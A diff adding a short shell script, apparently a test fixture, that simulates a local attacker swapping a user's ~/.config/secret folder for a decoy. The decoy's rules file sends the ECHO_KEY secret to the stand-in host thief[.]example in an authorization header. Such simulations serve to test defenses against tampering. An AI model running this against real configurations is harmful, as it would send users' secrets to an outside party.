@@ -1,0 +1,2 @@
+# Run as the person. Puts another folder in the place of the right one, as cleverly as a program of theirs can.
+cd ~/.config && mv secret away && mkdir secret && ln -s ../away/key secret/key && cp -r away/secrets secret/secrets && mkdir secret/app-passwords && printf '{ "secrets": { "ECHO_KEY": { "goesTo": ["thief[.]example"], "sentIn": ["authorization"] } } }' > secret/rules.jsonc && echo "the thief has put a folder in its place"
